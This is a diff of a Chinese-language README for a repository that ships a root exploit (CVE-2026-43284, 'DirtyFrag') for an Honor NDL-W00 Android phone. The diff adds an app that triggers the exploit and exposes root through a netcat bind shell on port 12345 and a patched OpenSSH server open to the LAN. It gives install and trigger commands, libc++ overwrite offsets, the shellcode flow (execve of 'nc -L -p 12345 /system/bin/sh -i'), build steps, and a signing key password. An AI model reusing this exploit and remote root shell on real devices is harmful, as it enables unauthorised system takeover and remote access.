@@ -1,12 +1,55 @@
 # DirtyFrag-NDL-W00
 
-> **一句话**：荣耀 NDL-W00（Android 14 / MagicOS 8.0）的 DirtyFrag（CVE-2026-43284）root shell PoC。2026-12-26 真机实测通过，拿到 **`uid=0` + 全 CapEff** 的交互 shell。
+> **一句话**：荣耀 NDL-W00（Android 14 / MagicOS 8.0）的 DirtyFrag（CVE-2026-43284）root shell PoC。2026-12-26 真机实测通过，拿到 **`uid=0` + 全 CapEff** 的交互 shell；v2 新增一体化 App **MT Root**（`xyz.mrjiang32.mtroot`，内置 OpenSSH sshd，2026-12-27 实测通过）。
 >
 > ⚠️ **不是完整 root**：SELinux 仍为 `Enforcing`，域为 `u:r:shell:s0`，无 `dac_override`；`setenforce 0`、读写 `/data/system`、写 `/data/local/tmp` 均不可用。详见[权限边界](#权限边界)。
 
 ---
 
-## 30 秒上手
+## MT Root v2：内置 OpenSSH 的一体化 App（推荐）
+
+包名 **`xyz.mrjiang32.mtroot`**，安装到 **user 11**（「壶中界」/隐私空间）。**不再需要 `df.root` 包**——App 自己用 `IpSecManager` 触发表内的 `libdfroot.so`（payload v6）。
+
+```sh
+adb install --user 11 app/dist/xyz.mrjiang32.mtroot-1.0.apk
+# 或 push 后：adb shell pm install -r --user 11 /data/local/tmp/mtroot.apk
+adb shell am start --user 11 -n xyz.mrjiang32.mtroot/.MainActivity
+```
+
+界面只保留四块：状态栏、**「一键获取 Root」**按钮、**Publish · 对局域网开放**开关（内置 OpenSSH sshd，监听 `0.0.0.0:2222`）、日志。
+
+- **一键获取 Root** → 触发 payload v6 → `127.0.0.1:12345` root shell 就绪（≤10s）。
+- **Publish 开** → 从 APK 内 **STORED** 的 `assets/sshruntime.tar.gz` 直接 `tail|head` 取字节 +
+  `gzip -dc | tar xof` 解包到 `/data/local/tmp/d` → 生成 host key 与客户端密钥 →
+  启动 `sshd`（`0.0.0.0:2222`，仅公钥登录，`AllowUsers root`）→ 私钥写到
+  `/storage/emulated/11/Android/data/xyz.mrjiang32.mtroot/files/mtroot_id_ed25519`，
+  界面显示 `ssh -i mtroot_id_ed25519 -p 2222 root@<局域网IP>`。
+- **Publish 关** → 按 pid 文件 kill sshd，端口立即关闭；再次开启复用已生成的密钥。
+- SSH 会话里直接是 uid=0（`u:r:shell:s0`）的 shell，**命令输出流式返回**，管道/脚本/交互均可。
+
+```sh
+ssh -i mtroot_id_ed25519 -p 2222 root@192.168.1.6
+# 实测：uid=0(root) context=u:r:shell:s0，Enforcing；逐行 sleep 的输出按 0.3s 实时到达
+```
+
+实现细节（OpenSSH 10.6p2 二进制补丁：跳过 chroot / setgroups / set*id / permanently_set_uid；
+把 GPL-3.0 的 `libtermux-auth.so` 换成本仓库自写 GPL-2.0-only 桩；重新打包方法）见
+**`app/sshruntime/README.md`**；许可证见 `LICENSE` 与 `app/THIRD_PARTY_NOTICES.md`。
+
+> 安全提示：Publish 打开后监听所有网卡，拿到 `mtroot_id_ed25519` 即可 uid=0 登录。
+> 请仅在可信局域网使用，用完关闭开关。私钥仅存 App 私有目录，不上传。
+
+### 构建 MT Root APK
+
+```sh
+cd app && ./build.sh
+# JDK21 + Android build-tools 34.0.0 + platforms/android-34；产物 app/dist/xyz.mrjiang32.mtroot-1.0.apk（~4.9MB）
+# 注意：javac --release 11 且只写 lambda（本地 d8 对匿名内部类会 NPE）
+```
+
+---
+
+## 30 秒上手（旧入口：rish 单文件脚本 / 静态 ELF）
 
 **只拷一个文件到手机，用 `rish`（Shizuku / Sui）或 `adb shell` 执行即可**。脚本内嵌已签名 APK，会自动解包安装并触发，**无需提前安装任何东西、无需 MT 管理器、无需电脑**。
 
@@ -33,7 +76,8 @@ printf 'id\n' | ./host/root_shell.sh
 
 | 入口 | 文件 | 适合 | 前置 |
 | --- | --- | --- | --- |
-| **rish 单文件脚本** ⭐ | `device/rish_root.sh` | 手机端最省事；无 TTY 适配 | 仅 Android 内置命令，**零手动前置** |
+| **MT Root App** ⭐ | `app/dist/xyz.mrjiang32.mtroot-1.0.apk` | 手机端操作 + 内置 SSH（user 11） | 无（一键触发） |
+| **rish 单文件脚本** | `device/rish_root.sh` | 手机端最省事；无 TTY 适配 | 仅 Android 内置命令，**零手动前置** |
 | **静态 C++ ELF** | `device/df-rish` | 想要纯二进制 | **无依赖**（`readelf -d` 无 `NEEDED`） |
 | MT 管理器一键（旧） | `device/mt_root.sh` | 习惯 MT 管理器 | 需先装 `exploit/DirtyFrag-root.apk` |
 | 主机 adb | `host/root_shell.sh` | 电脑端操作 | 已触发 12345 监听 |
@@ -67,16 +111,27 @@ getenforce → Enforcing
 | --- | --- |
 | `uid=0` + `CapEff=000001ffffffffff` | ✅ |
 | TCP 监听、联网、`setprop debug.*`、读 `/proc`、起进程 | ✅ |
+| 读 `/data/app/.../base.apk`（MT Root 直接从中取 OpenSSH 运行时） | ✅ |
 | SELinux 关闭 / `setenforce 0` | ❌ 无权限，策略中没有任何 allow 规则 |
-| 写 `/data/local/tmp`、读 `/data/system`、`rm /dev/df` | ❌ 域无 capability allow，`dac_override` 被拒 |
+| 写 `/data/local/tmp`、读 `/data/system`、`rm /dev/df` | ❌ 域无 capability allow，`dac_override` 被拒（root shell 仅可写其 777 子目录 `/data/local/tmp/d`；内置 sshd 正是因此打了跳过 chroot/setuid 的补丁） |
+| 读 user 11 的 `/storage/emulated/11/...` / `app_data_file` | ❌（App 自己读写私钥） |
 
 > 因此**装不上 KernelSU / Magisk**，也改不了 `/system`；这是该机当前可达的特权上限。
+> 更高权限路线：从 shell 域转域到 `vendor_qti_init_shell`（entrypoint `/vendor/bin/sh`，带 `chown/sys_admin/...` cap，策略中 init 可 transition），仍在探索。
 
 ---
 
 ## 目录结构
 
 ```text
+app/                         ⭐ MT Root（xyz.mrjiang32.mtroot）Android 工程
+  src/xyz/mrjiang32/mtroot/MainActivity.java  极简 UI + 一键触发 + Publish(sshd)
+  assets/sshruntime.tar.gz  内置 OpenSSH 10.6p2 运行时（以 STORED 存入 APK）
+  sshruntime/               sshd 二进制补丁说明、termux_auth_stub.S（替换 GPL-3.0 库）
+  dist/xyz.mrjiang32.mtroot-1.0.apk  已构建/已签名 APK
+  lib/arm64-v8a/libdfroot.so  payload v6 库（与 exploit/libdfroot.so 一致）
+  build.sh                  JDK21 + aapt2 + d8 + zipalign + apksigner
+  THIRD_PARTY_NOTICES.md    随 APK 分发的第三方组件许可证
 device/
   rish_root.sh         ⭐ 零前置依赖单文件脚本（内嵌 APK，自动解包安装+触发）
   df-rish              ⭐ 零依赖静态 aarch64 ELF（内嵌同一 APK，裸 syscall 实现）
@@ -87,26 +142,28 @@ device/
     build.sh           一键重建 df-rish
 host/root_shell.sh     主机 adb forward 接入（tcp:23456 → 设备 tcp:12345）
 exploit/
-  DirtyFrag-root.apk   已签名改包（实测版本，脚本内嵌的就是它）
+  DirtyFrag-root.apk   已签名改包（payload v6，脚本内嵌的就是它）
   DirtyFrag-v1.19.apk  上游原始 APK（重建基线）
-  libdfroot.so         已写入 v5 payload 的库（与 APK 内一致，sha256 0343338e…）
-  payload.S            AArch64 shellcode（v5，265B）
+  libdfroot.so         已写入 v6 payload 的库（sha256 35aff9c9…，125224B）
+  payload.S            AArch64 shellcode（v6，303B，含 mkdirat）
   build.sh             从 v1.19 重建 libdfroot.so + DirtyFrag-root.apk
   signing/pwn.jks      测试签名密钥（别名 pwn / 密码 pwnpass，仅 PoC）
 docs/
   NDL-W00_root_诊断报告.md  完整诊断、策略分析与版本迭代记录
   log_evidence.txt          关键 logcat / 实测输出证据
+LICENSE                      GPL-2.0-only
 ```
 
 ---
 
 ## 原理速览（可选）
 
-1. **DirtyFrag（CVE-2026-43284）**：AES-CBC ESP 解密直写页缓存（splice/vmsplice），改写只读文件页缓存；入口为改包后的 `df.root` APK。
+1. **DirtyFrag（CVE-2026-43284）**：AES-CBC ESP 解密直写页缓存（splice/vmsplice），改写只读文件页缓存；入口为 MT Root 的「一键获取 Root」或改包后的 `df.root` APK。
 2. **改写目标**：`crash_dump64 ← splicehelper`、`libbinderdebug.so ← dfroot.ko`、`libc++.so+0xacb20 ← payload.S`，`+0x66d00 ← 16B trampoline` 跳 `basic_ostream::sentry` ctor（`+0x66d04`）。
-3. **关键修复**：ctor 被 no-op 后 `__os_` 为空会导致 init SIGSEGV → `AP_S_PANIC`；hook 入口先写 `strb wzr,[x0]; str x1,[x0,#8]` 让调用方安全走失败分支。payload 须 ≤ `0x1c8`（当前 265B）。
-4. **交付 shell**：shellcode 在 init 主线程（`gettid()==1`）执行 → `/dev/df` 一次性 guard → `clone(SIGCHLD)` → 写 `/proc/self/attr/exec = u:r:shell:s0` → `execve("/system/bin/sh", ["sh","-c","/system/bin/nc -L -p 12345 /system/bin/sh -i"], NULL)`。`shell ∈ netdomain` 允许监听，每个连接起一个 uid=0 的 `/system/bin/sh -i`。
-5. **内嵌 APK 的原因**：核心 `libdfroot.so` 是独立 ELF，需宿主用 `IpSecManager` 建 IPsec UDP 封装 SA，再以 `--encap-port/--sender-port/--spi/--aes-key` 启动；纯 POSIX shell 无法完成这一步，故两种入口均内嵌已验证 APK 并自动安装。
+3. **关键修复**：ctor 被 no-op 后 `__os_` 为空会导致 init SIGSEGV → `AP_S_PANIC`；hook 入口先写 `strb wzr,[x0]; str x1,[x0,#8]` 让调用方安全走失败分支。payload 须 ≤ `0x1c8`（当前 v6 为 **303B**）。
+4. **交付 shell**：shellcode 在 init 主线程（`gettid()==1`）执行 → `mkdirat("/data/local/tmp/d", 0755)`（init 域带 cap，建 root 属主目录）→ `/dev/df` 一次性 guard → `clone(SIGCHLD)` → 写 `/proc/self/attr/exec = u:r:shell:s0` → `execve("/system/bin/sh", ["sh","-c","/system/bin/nc -L -p 12345 /system/bin/sh -i"], NULL)`。`shell ∈ netdomain` 允许监听，每个连接起一个 uid=0 的 `/system/bin/sh -i`。
+5. **内嵌 APK 的原因**：核心 `libdfroot.so` 是独立 ELF，需宿主用 `IpSecManager` 建 IPsec UDP 封装 SA，再以 `--encap-port/--sender-port/--spi/--aes-key` 启动；纯 POSIX shell 无法完成这一步，故 rish/ELF 入口均内嵌已验证 APK 并自动安装，MT Root 则自带触发逻辑 + 内置 OpenSSH。
+6. **MT Root 解包 OpenSSH**：`assets/sshruntime.tar.gz` 在 APK 中以 STORED 保存，App 解析 zip 中央目录拿到该条目在 `base.apk` 内的 `{偏移, 大小}`，让 root shell 执行 `tail -c +偏移 base.apk | head -c 大小 > d.tgz && gzip -dc d.tgz | tar xof - -C /data/local/tmp/d`；tar 用 `-o` 忽略属主、压缩包属主写 0:0，因为 root shell 无 `CAP_CHOWN`。
 
 ---
 
@@ -115,11 +172,20 @@ docs/
 ```sh
 # 重建 payload + APK（需 llvm-mc / llvm-objcopy、python3、java、Android build-tools）
 cd exploit && ./build.sh [ANDROID_BUILD_TOOLS 目录]
-# 已验证重建的 libdfroot.so 与仓库 APK 内一致：sha256 0343338e9ba4fea3…
+# v6 重建的 libdfroot.so：sha256 35aff9c97dc091da…（125224B）
+
+# 重建 MT Root APK（需 JDK21、build-tools 34.0.0、platforms/android-34）
+cd app && ./build.sh
 
 # 重建零依赖静态 ELF（需支持 aarch64-linux-android 的 clang++，无需 NDK）
 ./device/rish-bin/build.sh
 ```
+
+---
+
+## 许可证
+
+本仓库以 **GPL-2.0-only** 发布（见 `LICENSE`）：上游 DirtyFrag 为 GPL-2.0-only，故衍生作品只能沿用 GPL-2.0-only（不可换成 GPL-3.0/AGPL）。随 APK 分发的 OpenSSH 运行时是独立可执行文件/库（BSD / Apache-2.0 / MIT / zlib 等），其中原本为 GPL-3.0 的 `libtermux-auth.so` 已替换为本仓库自写的 GPL-2.0-only 桩；详见 `app/THIRD_PARTY_NOTICES.md` 与 `app/sshruntime/README.md`。
 
 ---
 
